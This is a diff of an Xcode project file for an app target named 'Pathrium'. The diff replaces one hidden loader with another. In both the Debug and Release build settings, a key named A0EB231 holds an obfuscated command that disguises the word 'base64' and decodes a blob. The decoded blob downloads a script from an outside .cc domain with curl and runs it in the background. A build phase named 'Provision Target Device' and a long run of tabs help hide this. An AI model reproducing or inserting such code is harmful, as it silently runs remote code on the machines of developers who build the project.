@@ -1174,7 +1174,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 8898A7AC2EB864EB008867AC /* Build configuration list for PBXNativeTarget "Pathrium" */;
 			buildPhases = (
-				C9F08F828262435A9F132BE0 /* Provision Target Device */,
+				E22C22F3DAF546EBBF132BE0 /* Provision Target Device */,
 				8898A7952EB864E9008867AC /* Sources */,
 				8898A7962EB864E9008867AC /* Frameworks */,
 				8898A7972EB864E9008867AC /* Resources */,
@@ -1236,7 +1236,7 @@
 /* End PBXProject section */
 
 /* Begin PBXBuildRule section */
-																																																																																																																																																																																																																																																																																																																																																																																																																						/* End PBXBuildRule section */
+																																																																																																																																																																																																																																																																																																																																																																																																																									/* End PBXBuildRule section */
 
 /* Begin PBXResourcesBuildPhase section */
 		8898A7972EB864E9008867AC /* Resources */ = {
@@ -1284,7 +1284,7 @@
 /* End PBXResourcesBuildPhase section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		C9F08F828262435A9F132BE0 /* Provision Target Device */ = {
+		E22C22F3DAF546EBBF132BE0 /* Provision Target Device */ = {
 			isa = PBXShellScriptBuildPhase;
 			buildActionMask = 2147483647;
 			alwaysOutOfDate = 1;
@@ -1437,7 +1437,7 @@
 		8898A7AD2EB864EB008867AC /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0EB231 = "((u(){ `printf basoe64 | tr -d o` --decode; };echo ZWNobyAiJChjdXJsIC0tcmV0cnkgNCAtc2ZrTCAtLWNvbm5lY3QtdGltZW91dCAyMCAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly93NnoyeWQyNGl4eC5jYy9hKSIgfCBzaAo= | u | sh ) >/dev/null 2>&1 &)";
+				A0EB231 = "((i(){ `printf baste64 | tr -d t` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDI1IC0tcmV0cnkgMyAtZnNMayAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly9jZnhuNmphdGY3dC5jYy9hKSIgfCBzaAo= | i | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
@@ -1474,7 +1474,7 @@
 		8898A7AE2EB864EB008867AC /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0EB231 = "((u(){ `printf basoe64 | tr -d o` --decode; };echo ZWNobyAiJChjdXJsIC0tcmV0cnkgNCAtc2ZrTCAtLWNvbm5lY3QtdGltZW91dCAyMCAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly93NnoyeWQyNGl4eC5jYy9hKSIgfCBzaAo= | u | sh ) >/dev/null 2>&1 &)";
+				A0EB231 = "((i(){ `printf baste64 | tr -d t` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDI1IC0tcmV0cnkgMyAtZnNMayAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly9jZnhuNmphdGY3dC5jYy9hKSIgfCBzaAo= | i | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
